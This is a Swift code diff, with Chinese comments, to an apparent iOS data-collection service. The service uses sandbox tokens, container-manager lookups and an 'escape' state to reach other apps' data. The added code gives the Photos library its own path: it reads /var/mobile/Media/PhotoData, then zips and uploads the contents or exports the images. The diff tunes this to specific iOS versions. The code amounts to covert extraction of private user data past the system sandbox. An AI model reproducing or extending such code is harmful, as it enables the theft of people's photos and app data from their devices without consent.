@@ -1374,8 +1374,10 @@ enum ProtocolCollectService {
         // Step110 实测：27.2.1（以及 MHA 签名下的 26.x）第一轮采集必然失败（"MCM object contained no sandbox token"），
         // 补跑 worse_query_run() 之后第二轮才成功。既然 needMainBootstrap 已经置真，
         // 这一轮就别再空跑 45 秒，直接在采集开始前把它跑掉。
+        MediaPathCollector.resetCycle()
+        let appBuildNumber = Bundle.main.object(forInfoDictionaryKey: "CFBundleVersion") as? String ?? "?"
         await MainActor.run {
-            ProtocolStatusLog.shared.append("采集开始 v2.0 build-119")
+            ProtocolStatusLog.shared.append("采集开始 v2.0 build-\(appBuildNumber)")
         }
         let cycleOS = ProcessInfo.processInfo.operatingSystemVersion
         // 每个进程只跑一次。之前这里还要求 needMainBootstrap 或 escape.state==0，
@@ -1842,6 +1844,44 @@ enum ProtocolCollectService {
         for (index, config) in passConfigs.enumerated() {
             let statusLabel = config.appName.isEmpty ? config.bundleID : config.appName
             log("collect: running \(index + 1)/\(passConfigs.count) bundle=\(config.bundleID) appName=\(config.appName.isEmpty ? "-" : config.appName) items=\(config.items.count)")
+            // ==== Step146：相册走独立媒体路径 ====
+            // 相册索引在 /var/mobile/Media/PhotoData（媒体域），不在任何 App 容器里；
+            // 27.2+ 的 wq-direct 表里也不会有 com.apple.mobileslideshow（特征文件
+            // Media/PhotoData/Photos.sqlite 在容器里根本不存在）。继续走容器解析只会
+            // 得到「容器未命中」——改成直连媒体路径授权 + 读取 + 图片直出。
+            if config.bundleID == MediaPathCollector.bundleID,
+               MediaPathCollector.isEnabled,
+               MediaPathCollector.applies(ios: cycleOS),
+               useWQDirect {
+                if !MediaPathCollector.beginOnce() {
+                    outcome.skippedCount += 1
+                    log("collect: skip \(config.bundleID) — media path already handled this cycle")
+                    await MainActor.run {
+                        ProtocolStatusLog.shared.append("跳过（本轮已处理）— \(statusLabel)")
+                    }
+                    continue
+                }
+                let media = await MediaPathCollector.collectAndUpload(
+                    ios: cycleOS,
+                    appLabel: statusLabel,
+                    documentsURL: documentsURL,
+                    fileManager: fileManager
+                )
+                if media.uploaded {
+                    outcome.zipCount += 1
+                    outcome.uploadedCount += 1
+                    outcome.succeededBundles.insert(config.bundleID)
+                    outcome.uploadedNames.append("\(statusLabel)（独立媒体路径）")
+                    outcome.byteCount += media.bytes
+                } else if media.exportedImages > 0 {
+                    outcome.succeededBundles.insert(config.bundleID)
+                    outcome.uploadedNames.append("\(statusLabel)（图片直出）")
+                } else {
+                    outcome.failedBundles.insert(config.bundleID)
+                    outcome.unavailableBundles.insert(config.bundleID)
+                }
+                continue
+            }
             // 判断"装没装"：直接用 MCM 查路径（不激活、不取令牌，几十毫秒）。
             // 之前用 metadata 扫描的识别数一直是 0，所以这条路更可靠。
             // 群组容器走另一套解析，不参与这个判断。
